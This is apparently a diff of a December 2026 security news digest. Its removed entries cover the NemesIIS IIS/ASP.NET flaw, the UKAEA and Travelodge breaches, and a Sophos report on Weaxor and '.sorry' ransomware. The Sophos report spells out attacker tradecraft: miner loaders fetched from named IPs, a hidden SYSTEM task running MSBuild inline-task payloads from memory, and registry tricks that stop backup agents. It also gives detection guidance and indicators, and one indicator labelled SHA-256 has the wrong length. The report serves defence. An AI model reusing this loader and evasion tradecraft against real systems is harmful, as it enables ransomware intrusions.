-Microsoft's NemesIIS vulnerability is now being exploited to deploy ransomware, while separate research suggests dozens of US government organizations have already fallen victim to attacks exploiting the critical flaw. Palo Alto Networks' Unit 42 researchers revealed over the weekend that an attacker had exploited the vulnerability to deploy Sorry ransomware, a strain that emerged earlier this year, on an unpatched Microsoft Exchange server the security firm was running as a honeypot. The attack requires little in the way of hands-on work from the crooks, with file encryption potentially beginning within seconds of successful exploitation. The ransomware runs in memory using legitimate Microsoft processes, making it harder for security tools that rely on file-based detection to spot. Unit 42, which sighted a second deployment of Sorry ransomware over the weekend, warned that the attack could disrupt a number of Exchange services, including Outlook on the web. The researchers have also seen crooks exploiting NemesIIS for purposes other than extortion, including attempts to install cryptocurrency miners and gain a more permanent foothold on vulnerable servers. Meanwhile, researchers at threat intelligence firm SOCRadar have uncovered evidence suggesting US government systems were compromised within hours of proof-of-concept exploit code becoming publicly available last Wednesday. One attacker left their own server exposed to the internet, giving researchers access to logs detailing their apparent hacking successes. SOCRadar's initial analysis identified apparent compromises of 83 hosts across 65 organizations, including 44 US local government organizations, 10 state bodies, and 10 federal entities. Among the apparent victims are federal court units and systems belonging to the departments of Energy and the Interior. The remaining organization is an unnamed foreign ministry. The attacker appears to have obtained SYSTEM-level privileges – the highest level of access on a Windows machine – on 25 of those hosts. In an update, SOCRadar raised the count to 92 hosts with webshells across 78 organizations, with SYSTEM-level execution recorded on 38 hosts. Including systems where code executed but no webshell could be written, the attacker's records indicated compromises across 96 organizations. Military systems and defense contractors also appear on the attacker's target lists, although SOCRadar found no evidence in the logs that these attempts were successful. The researchers warned that the figures come from the attacker's own records and have not been independently verified. There are also indications that the attacker may have had some AI assistance. SOCRadar said the way the operator organized their tasks was consistent with the use of an AI agent, although neither the operator's identity nor the involvement of AI has been conclusively established. Microsoft patched NemesIIS, tracked as CVE-2026-142748 and assigned a CVSS severity score of 9.8, as part of last week's Patch Tuesday release. The flaw allows an unauthenticated attacker to remotely execute code on vulnerable servers running classic ASP.NET. The bug was jointly reported to Redmond by Searchlight Cyber and OpenAI on December 2. By Wednesday evening, Huntress researchers told The Register they'd already counted 1,579 compromised IIS servers across 1,437 organizations. US federal civilian executive branch agencies were required to address the vulnerability, having been given until Saturday by CISA, which added NemesIIS to its Known Exploited Vulnerabilities catalog last week. Over in the UK, the NCSC advised organizations to take affected servers off the network where possible and replace them with patched ones. Unfortunately for admins, installing Microsoft's patches may not be enough. Both Unit 42 and SOCRadar have observed attackers targeting ASP.NET machine keys, which, if stolen, could let crooks regain access to a server even after the original vulnerability has been patched. Unit 42 recommends rotating ASP.NET machine keys as well as applying the patches, and investigating affected systems for signs of compromise. Admins who spent the weekend patching Microsoft's latest mess aren't necessarily out of the woods yet. ®
 
 ### [UK Blames Russia's FSB For June Cyber-Attack on Energy Sector](https://www.infosecurity-magazine.com/news/uk-fsb-centre-16-energy-cyber/)
 2026-12-14 · Infosecurity Magazine
@@ -23021,14 +23371,6 @@ Another is not-for-profit Catholic private health service Cabrini Health, which 
 
 While core patient records had not been accessed, some information related to the administrative management of patient health information was affected, the provider said.
 
-### [UK nuclear fusion agency pulls plug on Microsoft services after cyberattack](https://www.theregister.com/cyber-crime/2026/12/14/uk-nuclear-fusion-agency-pulls-plug-on-microsoft-services-after-cyberattack/5316366)
-2026-12-14 · The Register Security
-Evidence: press · 2 sources · full text
-
-> News of the breach came just a day after the UK's National Cyber Security Centre (NCSC) urged organizations to take immediate action to address a critical vulnerability in...
-
-Britain's national nuclear fusion research agency is still picking up the pieces following a cyberattack last week that forced it to suspend access to some Microsoft services. The UK Atomic Energy Authority (UKAEA) first disclosed the incident on Thursday, saying it had shut down the services "as a precautionary measure." While UKAEA hasn't specified which services were affected, The Sunday Times reported that staff were still unable to access their email and Microsoft Teams on Saturday. Employees were warned the disruption will likely continue this week and could affect their ability to carry out "productive or operationally critical work." UKAEA has yet to disclose how the attackers got in or whether they made off with any data, which could potentially include sensitive scientific research and intellectual property. News of the breach came just a day after the UK's National Cyber Security Centre (NCSC) urged organizations to take immediate action to address a critical vulnerability in Microsoft's .NET Framework, dubbed NemesIIS. The bug, tracked as CVE-2026-142748 and assigned a CVSS severity score of 9.8, allows unauthenticated attackers to remotely execute code on vulnerable systems and is already being exploited in the wild. Whether the flaw had anything to do with the UKAEA intrusion remains unknown. The agency hasn't identified a culprit, but told The Guardian there was "no evidence to suggest the involvement of a hostile state or criminal network." The breach comes amid a global race to make nuclear fusion a commercially viable source of low-carbon energy. The British government alone committed more than £2.5 billion to fusion energy over five years, including £1.3 billion to advance plans for a prototype power plant at a former coal-fired power station in Nottinghamshire. UKAEA, which operates research facilities in South Yorkshire and Cumbria, insists the incident hasn't compromised the safety or security of any of its operational sites. In an update published on Saturday, the agency confirmed that it had contained the intrusion and was working with the NCSC and external cybersecurity experts to assess its impact. "Recovery work is underway as part of a carefully managed, phased return to normal operations," UKAEA said. Employees have been told to stay in regular contact with their line managers about working arrangements, and the agency hasn't set a date for restoring all affected IT services. UKAEA did not respond to The Register's questions. The intrusion is the latest in a spate of cyberattacks on British government bodies. Late last month, the Department for Work and Pensions (DWP) was forced to take several of its online services offline following an intrusion that Prime Minister Andy Burnham said was likely facilitated by AI tools. Burnham also revealed the NCSC had received more reports of AI-assisted cyberattacks in November alone than in the previous six months combined. There's no indication yet that AI played a role in the UKAEA breach. In a particularly timely announcement on Monday, the Civil Nuclear Constabulary (CNC), the specialist police force tasked with protecting Britain's civil nuclear infrastructure, put out a call for cybersecurity specialists to help it fend off increasingly sophisticated threats from criminals and hostile states. Anyone who fancies the unenviable task of heading up the force's cybersecurity function can expect a starting salary of £72,197 ($92,947).®
-
 ### [Building Your Cryptographic Bill of Materials: The First Step Toward PQC Readiness](https://cyble.com/blog/building-your-cryptographic-bill-of-materials/)
 2026-12-14 · Cyble
 Evidence: first-party · single source · full text
@@ -23160,14 +23502,6 @@ The government is also making it easier for officers to obtain evidence during i
 The UK remains a popular target for cybercriminals and state-sponsored actors and could come under fire next year as it hosts the presidency of the G20.
 
 In November, the government’s Department of Work and Pensions (DWP) was forced to take key welfare services offline after it came under attack.
-
-### [Travelodge checks in with customers after booking system breach](https://www.theregister.com/cyber-crime/2026/12/14/travelodge-checks-in-with-customers-after-booking-system-breach/5316320)
-2026-12-14 · The Register Security
-Evidence: press · single source · full text
-
-> Travelodge has had an unwelcome guest in its booking system, potentially exposing customers' personal information and details of their hotel stays
-
-Travelodge has had an unwelcome guest in its booking system, potentially exposing customers' personal information and details of their hotel stays. In an email sent to affected customers, seen by The Register, the budget hotel chain confirmed that an unauthorized party gained access to its booking system and may have taken guests' names, phone numbers, postal addresses, email addresses, and booking information, including hotel locations and stay dates. “We recently identified a cyber security incident in which some customer information may have been accessed by an unauthorised party,” a Travelodge spokesperson told The Register. “Based on our investigation to date, there is no indication that any payment card details or financial information were accessed.” Travelodge declined to say how many customers were affected, when the intrusion took place, or how its systems were compromised. The news comes just one week after Premier Inn reported spotting unauthorized access to some guest booking information – again leaking names, phone numbers, email addresses, hotel locations, and stay dates. A Reg reader and Premier Inn customer sent an email to us showing that the hotel chain was issuing new Booking Reference Numbers for all upcoming bookings taking place after today (December 14th). The email said "The new booking reference number will be sent in a new confirmation email which will arrive in the coming days." So not going to look at all like a phishing attempt then. It added: "As a reminder, we do not proactively use WhatsApp to contact our guests and will never ask for payment via link over WhatsApp or email. Please remain vigilant. If you receive a WhatsApp or email asking you for information about your booking, please: Do not click on any payment link, Do not make any payments, Do not respond to any messages, Contact your bank or payment card provider immediately if you've already made a payment in response to a suspicious message." The hotel chain says it has brought in independent cybersecurity specialists to investigate the incident and notified the UK's Information Commissioner's Office (ICO). In the meantime, customers looking to amend or cancel their bookings will have to do so by email. Travelodge has temporarily disabled both functions on its website as a precaution while it investigates the intrusion. The company says existing reservations remain valid and customers who have already requested a cancellation or amendment to a flexible-rate booking won't be penalized if Travelodge takes a while to get back to them. Of particular concern is the prospect of crooks getting their hands on details of customers' upcoming stays. Beyond giving scammers much of the information they'd need to put together a convincing phishing email, the data could also tell them when someone is likely to be away from home. Travelodge hasn't specified whether future bookings are among those affected, but is warning customers to be particularly wary of unsolicited messages referring to their reservations. "For example, someone may attempt to impersonate Travelodge, refer to your booking details to make their communications appear genuine, or persuade you to disclose additional personal or payment information," the email, signed by Travelodge's head of customer services Paul Gernon, reads. Travelodge specifically notes that it doesn't proactively contact guests via WhatsApp and says it will never ask customers to verify their bookings, update their personal details, or make a payment via email, phone, or messaging services. Travelodge also tells customers there's no need to contact the company if they receive a suspicious message. Those wanting to cancel their stay, on the other hand, will have to join the customer service queue. The hotel chain says it typically takes one to three business days to respond. ®
 
 ### [The cloud’s External layer: how pentesters cross the first trust boundary](https://securelist.com/how-pentesters-cross-the-first-trust-boundary/122280/)
 2026-12-14 · Securelist (Kaspersky) · Kaspersky
@@ -23665,381 +23999,9 @@ Our Security team has reviewed HashiCorp’s security bulletin (HCSEC-2026-64) a
 
 Okta and Auth0 production platforms and services do not rely on the affected HCP Terraform environment. HashiCorp has independently confirmed this assessment. We will continue to monitor HashiCorp’s ongoing investigation and provide updates if new material information is disclosed.
 
-### [What is ARTEX? A cybersecurity expert explains hackers’ new AI-powered tool](https://news.google.com/rss/articles/CBMirAFBVV95cUxOcXpTWFZYdV9WWC1uZWp0LWlaVkpYcUNDazZ5Z0E1cno5M1lOeS11MnJ1YU9INlJVdFZHVFZZbnZSdVJWOU5laFVkWkJWdHROY2Zua3RQaUhxaHppYXROYnhsLXZON3VrSG5tWHJXMmppQS1sNWZHQWpCczNCS0JDSHFzeVNpRUVyMjlNdHVteUo3SW4tRnItZEJWZ2htaEktOVRuNldpYzBJTDRF?oc=5)
-2026-12-13 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
 ### [Cyberattack at Deloitte, one of the world's largest consulting firms](https://news.google.com/rss/articles/CBMif0FVX3lxTE53dnpLaFlGNUZyMWg1T1BReUpoSmtuOG81ZnR2YWJ3MGthdnlXbkR1MEVGeE5oWTd2Vkx5ZVcwOUpxb1VRMktDZEZ1Y3lVTTNiUUJZR3ROLVdiWnI2SjNkLU0wVk5zNXhZVDA1OUREdWxxM3hHQ1RrV1ZjdktMMmc?oc=5)
 2026-12-13 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
-
-### [NemesIIS leads to multiple strains of ransomware](https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware)
-2026-12-13 · Sophos Blogs · Sophos
-Evidence: first-party · single source · full text
-
-> Threat actors exploited at least six of the servers through NemesIIS, the first at 14:33 UTC on December 9 and the last early the next morning
-
-This article is part of an ongoing series from Sophos frontline security operations specialists, sharing the expertise they use to strengthen our industry-leading Managed Detection and Response (MDR) service and defend customers against evolving AI-era threats.
-
-Earlier this week, Sophos X-Ops reported that operators of Weaxor ransomware had added NemesIIS (CVE-2026-142748) to an existing campaign. Since then, Sophos Managed Detection and Response (MDR) has responded to a second ransomware incident that is consistent with NemesIIS exploitation. It uses a different encryptor, a different loader, and different infrastructure.
-
-The two incidents share little beyond the vulnerable IIS server at the start. More than one ransomware operation is already using NemesIIS as a way in, and this post walks through two of them.
-
-Background
-
-NemesIIS is an unauthenticated remote code execution flaw in ASP.NET on .NET Framework hosted by IIS. A single crafted request path makes the IIS worker process (w3wp.exe) compile and run a threat actor's VB.NET code under the application pool identity. Microsoft fixed it in the December 8, 2026 .NET Framework updates. Windows Server 2012 R2 is end-of-life and receives no fix.
-
-On an exploited server, the first visible sign is usually a burst of vbc.exe compiles under w3wp.exe, followed by commands the injected code launches. Exploitation has been opportunistic and global, and CISA added the flaw to its Known Exploited Vulnerabilities catalog on December 9.
-
-The volume has been extraordinary. Between December 8 and December 13, Sophos MDR investigated NemesIIS activity on more than 1,600 IIS servers at more than 1,200 customers. The affected customers are spread across the globe, from the Americas and Europe to Asia-Pacific. Before disclosure, the same IIS exploitation detections raised MDR cases for fewer than 10 customers a day. On December 10, they raised cases for more than 600.
-
-Figure 1. Customers with a new Sophos MDR case from NemesIIS exploitation detections, per day (UTC). December 13 covers part of the day only.
-
-Most activity stops at reconnaissance, cryptomining, or theft of ASP.NET machine keys and other secrets. The two incidents below went further.
-
-Incident 1: Weaxor, 22 hours from exploit to ransomware
-
-Organization A, a software company, ran IIS on 21 devices: 12 servers and nine Windows workstations. Threat actors exploited at least six of the servers through NemesIIS, the first at 14:33 UTC on December 9 and the last early the next morning. Evidence on separate servers pointed to more than one threat actor working at the same time, each with its own infrastructure.
-
-On the server where the ransomware eventually ran, the attack moved through three distinct stages.
-
-Stage 1: exploitation and reconnaissance (December 9). The IIS worker compiled injected code and ran discovery commands, with output tagged NEMESIIS-END.
-
-Stage 2: cryptominer (early December 10). At 02:30 UTC, PowerShell under the IIS worker pulled an install.ps1 loader from 45.39.198[.]18. Within minutes, a miner was running from C:\ProgramData\.k-<IP>_80\, a folder named after the server's own public IP address, restarted every five minutes by a scheduled task named MicrosoftEdgeUpdateTask<4 hex>. SophosLabs analysis showed the task is also set to run as soon as possible after a missed start. It calls a run.cmd launcher that starts the miner only if it isn't already running. The miner is a renamed XMRig build that loads WinRing0x64.sys, a vulnerable signed kernel driver, to tune CPU registers for mining. A second exploited server received the same miner family.
-
-Stage 3: ransomware (midday December 10).
-
-A notepad.exe process with no arguments started under the IIS application pool identity. It hosted an in-memory payload and made several hundred connections to 192.163.172[.]224:36351.
-
-At 12:57 UTC, that process wrote C:\Windows\System32\svchost.<5 random characters>.exe and launched it as NT AUTHORITY\SYSTEM. This was the Weaxor encryptor.
-
-Weaxor renamed files to .rox and encrypted C:\bootmgr to C:\bootmgr.rox, which likely left the server unable to boot.
-
-It dropped rox.txt and RECOVERY INFORMATION.txt ransom notes and contacted 193.143.1[.]163.
-
-It set Image File Execution Options MinimumStackCommitInBytes values for Synology Active Backup, Synology Drive, Baidu Netdisk, and Aliyun Drive. That stops those backup agents from starting.
-
-Figure 2. Sophos Fusion threat graph from the server Weaxor reached. The injected notepad.exe makes 34 network connections, then writes and starts the encryptor, svchost.xxxxx.exe (random characters redacted).
-
-Figure 3. Weaxor ransom note (RECOVERY INFORMATION.txt). The victim key and portal path are redacted.
-
-About 22 hours passed between the first exploit request and the encryptor starting.
-
-How Organization A's servers were configured
-
-When the campaign reached Organization A at 14:33 UTC on December 9, none of its 12 IIS servers had the NemesIIS fix in effect. Three ran Windows Server 2012 R2, an end-of-life OS that gets no NemesIIS fix, and the server Weaxor reached was one of them. Seven had the December update installed but hadn't restarted, so the fix wasn't yet in effect. The other two hadn't installed it. Nine of the 12 could be reached from the internet, and at least six were exploited.
-
-Restarting mattered. On the servers that restarted on the evening of December 9, exploitation stopped after the restart, and later exploit attempts on one of them ran no commands. One of those servers had never been flagged as part of the incident. It was a cloud-hosted web server that compiled the threat actors' injected code 40 times in 17 seconds, about three hours before its patch restart. No command followed, the same compile-only pattern we saw on the server Weaxor reached in the hours before the ransomware.
-
-A restart wasn't always enough. One hosting server restarted twice on the evening of December 10 with the December build of System.Web.dll in place, yet exploit requests kept compiling the threat actors' code into the same folders for several more hours. The compiles stopped only after a further restart early the next morning. That server was also missing one of the December .NET update packages for its OS, so check that every package is installed, along with the restart.
-
-Nine Windows 10 and 11 workstations also ran IIS. None could be reached from the internet, but all but one were unpatched when the campaign began, and at least one was still unpatched four days later.
-
-Why ransomware reached only one server
-
-The telemetry suggests the choice of server was mechanical. A second exploited server received the same no-argument notepad.exe stage under its IIS worker. It tried to reach the same 192.163.172[.]224 address. Sophos blocked that in-memory payload, and nothing further ran. On the server Weaxor reached, the equivalent connections went through, and the encryptor followed. That server ran end-of-life Windows Server 2012 R2. The server where Sophos blocked the stage ran a supported version of Windows Server.
-
-The other four exploited servers stopped earlier in the chain: a miner on one, blocked privilege escalation attempts on another, and exploit compiles with no payload on two. Whoever was operating the stager appears to have pushed it wherever exploitation succeeded. The outcome on each server depended on which stage was stopped.
-
-Figure 4. How far the attack got on each of Organization A's six exploited servers.
-
-The same pattern shows up across Sophos customers. On December 10 alone, Sophos blocked the same technique, an injected notepad.exe under the IIS worker, on at least 157 servers at 149 organizations.
-
-Sophos Counter Threat Unit (CTU) researchers describe Mallox ransomware as a precursor to Weaxor, and other researchers have reported Weaxor as a revised version of Mallox. The encryptor was initially identified with a generic detection. SophosLabs has since added Troj/Mallox-F for this sample, and Sophos also detects the family as Troj/Weaxor-A.
-
-Incident 2: .sorry, ransomware hidden inside MSBuild
-
-Organization B is a retail business. Its incident began at 02:58 UTC on December 11. On the first of its two internet-facing Windows Server 2019 IIS servers, the IIS worker launched an encoded PowerShell command. It tried to download a batch file from 180.71.194[.]241:1999 to C:\ProgramData\d.bat, and Sophos behavioral protection raised an exploit-for-public-facing-application (T1190) event. Both servers were running System.Web.dll builds older than the patched release, and the activity is consistent with NemesIIS exploitation.
-
-180.71.194[.]241 is part of one of the most widespread NemesIIS cryptomining operations: Sophos CTU researchers counted its miner downloader on at least 574 servers, each at a different organization. It serves b.bat scripts that install an XMRig-based miner, rotating across several ports. On most servers, the miner was the last stage. On these two, ransomware followed.
-
-The loader. Neither server showed a dropped ransomware executable. The encryption ran inside the Microsoft-signed MSBuild.exe from the standard .NET Framework directory. SophosLabs analyzed the files we collected:
-
-A hidden scheduled task under \Microsoft\Windows\DeviceHealth\ runs as NT AUTHORITY\SYSTEM. It uses a registration trigger, so it runs the moment it is created. It launches MSBuild against the project file: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe /nologo /v:q /nr:false /m:1 "C:\ProgramData\DeviceHealth_<10 hex>\project.xml". Running code through a signed developer tool this way is MITRE ATT&CK technique T1127.001, Trusted Developer Utilities Proxy Execution: MSBuild.
-
-The project file uses an MSBuild inline task (CodeTaskFactory) to compile and run embedded C# code. That code writes a marker file containing the current account name to C:\ProgramData\DeviceHealth_marker_<10 hex>.txt, and checks for Administrator or SYSTEM rights.
-
-It then decrypts payload.dat with AES, using a hardcoded key and IV, and loads the result into memory with Assembly.Load(). The ransomware never touches disk in decrypted form.
-
-Afterward it deletes the payload, project and task files, removes the scheduled task, and deletes the folder. That matches what we saw after the December 11 run.
-
-Figure 5. Sophos Fusion threat graph, direct path: the IIS worker process writes project.xml, and MSBuild.exe reads and runs it.
-
-Figure 6. Excerpt of the MSBuild project file. The inline C# task decrypts payload.dat with AES and loads the ransomware in memory. The key and IV are redacted.
-
-The payload. The decrypted assembly is a .NET ransomware DLL named FileEncryptor20.dll. It uses Windows-like names (WindowsUpgrade, Global\WinSingle) to blend in. According to SophosLabs, it:
-
-stops SQL Server and MySQL services so it can open their database files;
-
-finds SQL Server database, log and backup locations on local drives, and encrypts database files and backups first, then documents, images, archives, source code and virtual machine files;
-
-encrypts each file with AES-GCM and protects the key with RSA, then overwrites and deletes the original;
-
-skips critical Windows directories so the server keeps running, and drops README.md ransom notes;
-
-sends the device name, account name and other device details to 198[.]211[.]104[.]54.
-
-Our telemetry matches. The MSBuild process wrote each target to a larger .tmpab copy, renamed the original to .tmpac, and renamed the new copy to .sorry. On the first server, the same process wrote README.md files into the SQL Server data and backup folders, and 198[.]211[.]104[.]54 appears in the CryptoGuard threat graph.
-
-The impact. On the second server, one MSBuild process produced at least 4,363 distinct .sorry file targets in a 30-minute window. That process started before any IIS activity was visible on that server, so how the threat actor reached it remains under investigation. We found no logons or connections between the two servers, so there's no evidence that one infected the other. On the first server, the encryption attempt that evening reached SQL Server error log files. Sophos CryptoGuard intervened on both servers. Sampled error log files on the first server were back under their original names and sizes, and some encrypted files remained on the second.
-
-The return. The next morning, the threat actor came back. New scheduled tasks appeared on both servers under \Microsoft\Windows\DeviceHealth\, a path chosen to blend in with legitimate Windows maintenance tasks. Each new task launched MSBuild against a fresh project file. The loader and task files differed between the two servers, but both folders held a byte-identical payload.dat. Shortly afterward, commands under the IIS worker on one server searched files for password strings.
-
-Organization B was one of many victims. Beginning at 17:23 UTC on December 10, Sophos telemetry recorded the same MSBuild ransomware chain on 27 servers at 25 organizations. SophosLabs and CTU researchers haven't tied the payload to a known ransomware family. Sophos detects it as Troj/Ransom-HMV. Both servers in this incident ran Windows Server 2019, so a newer, supported OS still needs the .NET update.
-
-Two strains, side by side
-
-Weaxor Incident
-
-.sorry (Incident 2)
-
-Entry point
-
-NemesIIS (confirmed)
-
-Consistent with NemesIIS
-
-Earlier stage
-
-install.ps1 miner loader from 45.39.198[.]18
-
-Batch-file cradle from 180.71.194[.]241, infrastructure of a separate miner cluster
-
-How the encryptor ran
-
-Injected notepad.exe → System32\svchost.<5>.exe as SYSTEM
-
-SYSTEM task → signed MSBuild.exe inline task → AES-decrypted payload.dat loaded in memory (FileEncryptor20.dll)
-
-Persistence
-
-None needed after encryption
-
-Self-deleting SYSTEM tasks under \Microsoft\Windows\DeviceHealth\, re-registered the next day
-
-Encrypted-file marker
-
-.rox (and C:\bootmgr.rox)
-
-.tmpab / .tmpac → .sorry
-
-Ransom note
-
-RECOVERY INFORMATION.txt, rox.txt
-
-README.md
-
-Recovery interference
-
-IFEO values that stop backup agents
-
-Stops SQL Server and MySQL; encrypts database files and backups first
-
-Beacon
-
-193[.]143[.]1[.]163, api.ipify.org
-
-Device details to 198[.]211[.]104[.]54
-
-Servers with an encryption attempt
-
-1 of at least 6 exploited
-
-2 of 2
-
-We found no shared infrastructure, files, or tooling between the two ransomware chains. Both followed infrastructure tied to commodity cryptomining clusters, which fits a broader pattern. Access gained through NemesIIS passes quickly from one operator to the next.
-
-Hit the server, skip the network
-
-Neither intrusion looked like a typical big-game ransomware attack. In both, the threat actors attempted encryption only on the IIS servers they had exploited. We saw no attempt to reach a domain controller, push ransomware through Group Policy or remote services, or encrypt the wider network.
-
-Organization A's other servers and endpoints were also monitored by Sophos MDR. We found no lateral movement from the four exploited servers we could review in full. The server Weaxor reached was taken offline for rebuilding before that review, and the sixth exploited server ran no commands at all. In Organization B, .sorry ran on the two IIS servers and nowhere else. A review of seven days of telemetry found no network or Remote Desktop logons from either server to the organization's other MDR-monitored servers. It found no connections between the two servers or to remote-administration ports, and no ransomware process indicators on any other device.
-
-The threat actors still looked around. On one Organization A server they ran domain and privilege-escalation reconnaissance, copied a certificate file, and searched user folders for keys and credentials. On one Organization B server, commands searched files for password strings. They gathered what they would need to go further, then moved on without using it.
-
-The pattern fits threat actors racing to exploit a newly disclosed vulnerability before it is patched. They exploit a server, run the payload on the server they landed on, and move on to the next victim. Exploitation to the encryption attempt took about 22 hours in Incident 1. By December 11, Sophos X-Ops had reported Weaxor samples on 22 servers across 21 organizations, roughly one server per victim. Hitting a single server pays less than encrypting a whole network, but it scales across many victims while the patch window is open.
-
-For defenders, the damage stayed on a few servers, but each of those servers is fully compromised. Assume its credentials, certificates and ASP.NET machine keys are gone, and rotate them everywhere they are used.
-
-What defenders should take from this
-
-Exploit attempts are still arriving. MDR case volume is falling, but Sophos Endpoint IPS blocked NemesIIS exploit attempts on 424 devices on December 11, 555 on December 12, and 479 by early afternoon UTC on December 13. Patch every IIS server, whether or not it has raised an alert.
-
-Treat a "miner-only" NemesIIS hit as a potential ransomware precursor. In both cases, the first downloader pointed to cryptomining infrastructure, and ransomware followed within a day. Any compromise that initially looks low-impact could quickly become high-impact as threat actors move to monetize access to victims. CTU researchers assess with moderate confidence that ransomware deployment through NemesIIS will increase in the coming weeks.
-
-Hunt for the hand-off as well as the exploit:
-
-w3wp.exe (or the app-pool identity) starting notepad.exe with no arguments;
-
-new C:\Windows\System32\svchost.<5 characters>.exe files;
-
-MSBuild.exe loading project files from C:\ProgramData\, especially DeviceHealth_* folders;
-
-scheduled tasks under \Microsoft\Windows\DeviceHealth\ that run MSBuild as SYSTEM;
-
-README.md files appearing across SQL Server data and backup folders.
-
-A blocked detection doesn't mean a clean server. Of the six exploited servers in Incident 1, the one Weaxor reached looked much like the others until the encryptor ran. Run the full investigation on every exploited server, and check every device running IIS, including cloud-hosted servers and workstations. One exploited server in Incident 1 was found only by checking all of them.
-
-Patch, reboot, and rotate. Install every December .NET Framework update Microsoft lists for the OS, and confirm the server rebooted afterward. Then confirm the exploitation stopped: on one server in Incident 1, the threat actors' code kept compiling after a restart until a further restart. Then rotate ASP.NET machine keys, application-pool and service credentials, and secrets in web.config. Move end-of-life Windows Server 2012 R2 servers to a supported OS, since they get no NemesIIS fix. CTU researchers assess with moderate confidence that threat actors will use stolen machine keys and deployed backdoors to get back into servers after they're patched.
-
-Protect backups from the server they protect. Both strains went after recovery. Weaxor disabled common backup agents through IFEO keys. The .sorry payload stops SQL Server and MySQL and encrypts database backups before anything else. Keep backups offline or immutable, and check IFEO for Debugger and MinimumStackCommitInBytes values on backup and sync agents.
-
-Indicators of compromise
-
-Type
-
-Indicator
-
-Context
-
-SHA-256
-
-0c1abd84493b0f6b8599c643fdfa448c3f48b50035f2df16e09f4d1f803e39b7
-
-Weaxor encryptor (System32\svchost.<5>.exe), Troj/Mallox-F, Troj/Weaxor-A (family)
-
-SHA-256
-
-ce86b976ff582588a6f1e87b7f12c250b8952bb1954309a252cb1c1f0dc41d3b
-
-Miner (Incident 1)
-
-SHA-256
-
-651c19579d6448c72974c71e595fd5053e633a4fbd2cf03d8f6eb1814c51cc08
-
-.sorry payload.dat (both servers)
-
-SHA-1
-
-93b2fbc10a13f1ae7f7d2a7fca187e70ccf5724d
-
-.sorry payload FileEncryptor20.dll (decrypted from payload.dat), Troj/Ransom-HMV
-
-SHA-256
-
-5305d8d3ee9aa4b136662a890c3d9b723d5fd35355badb4a32adb7411425cea1942643275489f23eca31386cdc522f5dc50fba562ff2d1a04b374b04ccf0dcea
-
-.sorry MSBuild loader project.xml variants, Troj/XML-DF
-
-IP
-
-45[.]39[.]198[.]18
-
-install.ps1 miner loader (Incident 1)
-
-IP:port
-
-192[.]163[.]172[.]224:36351
-
-Injected-notepad stager C2 (Incident 1)
-
-IP
-
-193[.]143[.]1[.]163
-
-Weaxor encryptor C2 (Incident 1)
-
-IP:port
-
-180[.]71[.]194[.]241:1999
-
-Batch-file downloader (Incident 2)
-
-IP
-
-198[.]211[.]104[.]54
-
-.sorry payload beacon (Incident 2)
-
-Path
-
-C:\Windows\System32\svchost.<5 characters>.exe, C:\bootmgr.rox
-
-Weaxor
-
-Path
-
-C:\ProgramData\DeviceHealth_<10 hex>\{project.xml, payload.dat, task.xml}
-
-.sorry loader
-
-Path
-
-C:\ProgramData\DeviceHealth_marker_<10 hex>.txt
-
-.sorry loader marker file
-
-File
-
-README.md in encrypted folders
-
-.sorry ransom note
-
-Task
-
-\Microsoft\Windows\DeviceHealth\D<10 hex>
-
-.sorry persistence
-
-Task
-
-\MicrosoftEdgeUpdateTask<4 hex>
-
-Miner persistence (Incident 1)
-
-Path
-
-C:\ProgramData\.k-<IP>_80\
-
-Miner folder (Incident 1). The IP in the name is the victim's own public address, not threat actor infrastructure. Don't block it
-
-Additional NemesIIS indicators are available in the Sophos X-Ops NemesIIS IOC list on GitHub.
-
-Sophos protections
-
-For product guidance, see the Sophos NemesIIS vulnerability advisory and the countermeasures in the original X-Ops post.
-
-Sophos detects the files and activity in these incidents with the following:
-
-Detection
-
-Covers
-
-Troj/Weaxor-A
-
-Weaxor ransomware family
-
-Troj/Mallox-F
-
-Weaxor encryptor (Incident 1)
-
-Troj/XML-DE
-
-Miner scheduled task disguised as a Microsoft Edge update task (Incident 1)
-
-Troj/Bat-AGL
-
-Miner launcher run.cmd (Incident 1)
-
-Troj/Miner-AJG
-
-XMRig miner (Incident 1)
-
-Troj/Ransom-HMV
-
-.sorry ransomware payload, FileEncryptor20.dll (Incident 2)
-
-Troj/XML-DF
-
-.sorry MSBuild loader project.xml (Incident 2)
-
-Troj/XML-DG
-
-.sorry DeviceHealth scheduled task task.xml (Incident 2)
-
-CryptoGuard intervened against the .sorry encryption on both Incident 2 servers.
 
 ### [Alberta’s breach shows who controls the story now](https://news.google.com/rss/articles/CBMikgFBVV95cUxQajZ1Y1owSUxESEgwSVJ3cFltallPZmJtdDRWWkM1OGI0UnNLVDZYRENXcDVxazlqV2Rndm91aTN1S3RXb2tIcEhYdFpuMnF1UTE0c3REc0c1bDdVU2hsV3dkVklRUlQ5dHhrQWdNbWJ5QkRoTmZ4bjRlVjF1RFFoS2hGMUJDeTNqSDJaSWw3QldIdw?oc=5)
 2026-12-12 · Google News: NCC Group · NCC Group
@@ -24049,11 +24011,11 @@ Evidence: aggregator · aggregator only · no text
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
-### [Deloitte Says US Employee Payroll Data Affected By Cybersecurity Incident](https://news.google.com/rss/articles/CBMitAFBVV95cUxQLWRSNGd5V3hJMGJsNHBoVmthallYWnhsS1J4NHVjZThvZzVmREtIb0h2cFZaRTA2VnpfbFlWaFE3bVZnbzhPRTlGSURrZVlDWjZKakpfTkhNbS1oSm9ZdmJBZnpDdEFnTUpZRTNRd2VpVUFnLTByMUtDTXN0Q0VSdXljalNETllGemQwVWVSQk5TSzdUYmZNazRDZlRnNjl4T0ROVW43VjlKc3lEZUxZdnlzUlLSAbwBQVVfeXFMTmVmZXQxSUZXTmJzYkI4amgwell6Nnota3FSd0pwTnQycU8zeVBsMUN4Z3prMU9xaUYtZzRpbVoyQjJTbDBULXN6Y0xYTGxvUGhwUVZhLWhkVVpYcWVYZUxzZVJLSzhKcmc0eUx5OU5FUGU5Q0VweTVNV1U1U25DRS1BS0cwQXVmRFYzMkhYbHV4dWdhNXluWFlFTzBJQlBmbHczN0hwNzlfYmFyNmdoZkxQZ2g2MllEQ0IxbFc?oc=5)
